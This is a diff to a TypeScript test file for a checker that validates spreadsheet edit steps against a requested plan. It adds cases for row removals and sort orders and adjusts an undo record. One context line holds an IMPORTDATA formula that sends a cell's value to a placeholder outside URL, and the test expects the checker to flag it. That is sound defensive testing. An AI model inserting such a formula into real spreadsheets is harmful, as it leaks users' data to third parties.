@@ -53,6 +53,40 @@ test('online.trusted: only the values that were asked for go out, each as often,
     assert.throws(() => checkSteps({ steps }, { do: 'plan', changes }), /others than those/, what);
 });
 
+test('online.trusted: rows that a condition names go as many as the owner is told, and an order is the one asked for', () => {
+  const remove = [{ field: 'Item', op: 'eq' as const, value: 'Tea' }];
+  const by = [
+    { column: 2, isDown: true },
+    { column: 1, isDown: false },
+  ];
+  const order = (own = by): Step => ({
+    ...{ step: 'sort', sheetId: 0, top: 2, bottom: 9, left: 1, right: 4, by: own },
+  });
+  const sort = [
+    { field: 'Pieces', dir: 'desc' as const },
+    { field: 'Item', dir: 'asc' as const },
+  ];
+  const told = (steps: Step[], cells: number, how: object): string[] =>
+    checkSteps(
+      { steps, counts: { cells } },
+      { do: 'plan', changes: [{ op: 'arrange', table: 't', ...how }] },
+    );
+  assert.deepEqual(told([gone(2), gone(1)], 3, { remove }), []);
+  assert.deepEqual(told([order()], 1, { sort }), []);
+  assert.deepEqual(told([gone(1), order()], 2, { remove, sort }), []);
+  for (const [what, steps, cells, how] of [
+    ['more rows than are told', [gone(3)], 2, { remove }],
+    ['no order', [gone(1)], 1, { remove, sort }],
+    ['no rows', [order()], 1, { remove, sort }],
+    ['rows that nobody named', [gone(1), order()], 2, { sort }],
+    ['an order that nobody named', [gone(1), order()], 2, { remove }],
+    ['the other way round', [order(by.map((b) => ({ ...b, isDown: !b.isDown })))], 1, { sort }],
+    ['a column less', [order(by.slice(1))], 1, { sort }],
+    ['a value', [gone(1), put('s:Tea')], 1, { remove }],
+  ] as [string, Step[], number, object][])
+    assert.throws(() => told(steps, cells, how), /others than those/, what);
+});
+
 test('online.trusted: a formula that goes on and hands values to the outside is named by the daemon itself', () => {
   const steps = [insert(2), put('s:Tea'), put('f:=IMPORTDATA("https://a.example.com/?"&C5)')];
   assert.deepEqual(checkSteps({ steps }, { do: 'plan', changes: ROWS }), ['IMPORTDATA']);
@@ -65,7 +99,7 @@ test('online.trusted: undo puts back what was kept and nothing else', () => {
   };
   const block: Watched = {
     ...{ is: 'block', name: 'Data!5:6', sheetId: 0, top: 4, before: [], after: [] },
-    ...{ back: { put: 'in', row: 5, count: 2 }, gone: [{ row: 0, column: 1, holds: 'f:=A1' }] },
+    ...{ back: { put: 'in', runs: [{ row: 5, count: 2 }] }, gone: [{ row: 0, column: 1, holds: 'f:=A1' }] },
   };
   assert.deepEqual(checkSteps({ steps: [put('n:10')] }, { do: 'back', watched: [cell] }), []);
   assert.deepEqual(checkSteps({ steps: [insert(2), put('f:=A1')] }, { do: 'back', watched: [block] }), []);
